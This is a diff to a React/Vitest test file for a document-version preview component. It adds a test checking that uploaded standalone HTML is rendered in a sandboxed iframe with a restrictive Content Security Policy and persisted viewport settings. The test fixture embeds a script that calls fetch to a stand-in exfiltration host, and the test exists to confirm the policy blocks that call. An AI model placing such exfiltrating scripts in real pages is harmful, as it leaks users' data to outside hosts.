@@ -1,3 +1,4 @@
+import { QueryClient, QueryClientProvider } from "@tanstack/react-query";
 import {
   documentSeeds,
   createDocumentTestRuntime,
@@ -5,9 +6,11 @@ import {
   seedUploadedDocument,
 } from "@/test/document-scenarios";
 import { fireEvent, render, screen, waitFor } from "@testing-library/react";
+import { StrictMode } from "react";
 import { beforeEach, describe, expect, it, vi } from "vitest";
 
 import type { TeamHubClient } from "@/features/teamhub/teamhub-client";
+import { TeamHubRuntimeProvider } from "@/features/teamhub/teamhub-runtime";
 import type { TeamHubDocumentPreviewSession } from "@/features/teamhub/teamhub-types";
 import type { TestTeamHubRuntime } from "@/test/teamhub-test-runtime";
 import {
@@ -16,6 +19,10 @@ import {
 } from "@/test/teamhub-test-server";
 
 import { setOfficePreviewAdapterForTest } from "@/features/rooms/files/office-preview-adapter-loader";
+import {
+  clearHtmlViewportPreferences,
+  readHtmlViewportPreset,
+} from "@/features/rooms/files/html-artifact-workbench-lingerx/html-viewport-preference";
 import { DocumentVersionPreview } from "./document-version-preview";
 import { rememberUploadedImage } from "../files/uploaded-image-preview";
 import { teamHubData } from "@/features/teamhub/teamhub-api";
@@ -196,6 +203,70 @@ describe("Document Version media preview", () => {
       }
     },
   );
+
+  it("forwards documentId and versionId to HtmlArtifactWorkbench for CSP srcDoc instrumentation and viewport persistence", async () => {
+    clearHtmlViewportPreferences();
+    const { runtime } = await mediaDocument("standalone-html-csp");
+    const htmlPayload =
+      '<!doctype html><html><head><title>Standalone</title></head><body><main>Standalone HTML</main><script>fetch("https://evil.invalid/exfil");</script></body></html>';
+    const document = await seedRoomUpload(runtime, "standalone-html-upload", {
+      file: new File([htmlPayload], "standalone.html", { type: "text/html" }),
+      representationFormat: "html",
+    });
+    runtime.server.on(
+      "POST",
+      "/v0/document-versions/{documentVersionId}/preview-sessions",
+      () => ({
+        expires_at: "2026-09-07T12:00:00Z",
+        preview_url:
+          "https://preview.example.test/v0/document-previews/standalone-tok/standalone.html",
+      }),
+    );
+
+    const queryClient = new QueryClient({
+      defaultOptions: { queries: { retry: false } },
+    });
+    const downloadSpy = vi.spyOn(runtime.client, "downloadDocumentVersion");
+    const view = render(
+      <StrictMode>
+        <QueryClientProvider client={queryClient}>
+          <TeamHubRuntimeProvider runtime={runtime}>
+            <DocumentVersionPreview
+              client={runtime.client}
+              document={document}
+            />
+          </TeamHubRuntimeProvider>
+        </QueryClientProvider>
+      </StrictMode>,
+    );
+
+    const frame = await screen.findByTitle("Preview standalone.html");
+    await waitFor(() => {
+      const srcDoc = frame.getAttribute("srcdoc") ?? "";
+      expect(srcDoc).toContain("connect-src 'none'");
+      expect(srcDoc).toContain("frame-src 'none'");
+      expect(srcDoc).toContain("object-src 'none'");
+      expect(srcDoc).toContain("form-action 'none'");
+      expect(srcDoc).toContain("<main>Standalone HTML</main>");
+      expect(srcDoc).toContain('type:"bridge-init"');
+    });
+    expect(frame).toHaveAttribute("sandbox", "allow-scripts");
+    expect(downloadSpy).toHaveBeenCalledWith(
+      document.current_version!.id,
+      expect.objectContaining({
+        expectedSizeBytes: new TextEncoder().encode(htmlPayload).byteLength,
+      }),
+    );
+
+    // Viewport preset persists under document.id and Annotate mode uses instrumented picking (no fallback overlay).
+    fireEvent.click(screen.getByRole("radio", { name: "Tablet" }));
+    expect(readHtmlViewportPreset(undefined, document.id)).toBe("tablet");
+    fireEvent.click(screen.getByTestId("html-workbench-mode-annotate"));
+    expect(screen.queryByTestId("html-workbench-fallback-overlay")).toBeNull();
+
+    view.unmount();
+    clearHtmlViewportPreferences();
+  });
 
   it("loads the selected immutable Version through the canonical Document API", async () => {
     const { document, initialVersion, runtime } =
